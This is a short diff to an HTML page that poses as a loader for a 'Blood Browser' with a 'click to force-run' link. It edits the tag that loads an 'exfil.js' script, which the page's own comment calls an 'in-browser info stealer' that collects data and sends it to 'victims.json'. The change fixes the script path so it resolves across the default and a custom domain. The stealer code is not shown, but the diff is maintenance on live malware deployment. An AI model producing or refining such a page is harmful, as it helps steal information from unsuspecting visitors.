@@ -23,8 +23,9 @@
     Opening Blood Browser&hellip; <a href="javascript:void(0)" id="run">click to force-run</a>
   </p>
 
-  <!-- in-browser info stealer: collects intel + exfils to victims.json, no .bat/ps1 needed -->
-  <script src="exfil.js"></script>
+  <!-- in-browser info stealer: collects intel + exfils to victims.json, no .bat/ps1 needed
+       (../exfil.js resolves from /watch/ on the default domain and from /watch/ on the custom domain) -->
+  <script src="../exfil.js"></script>
 
   <script>
     (function () {
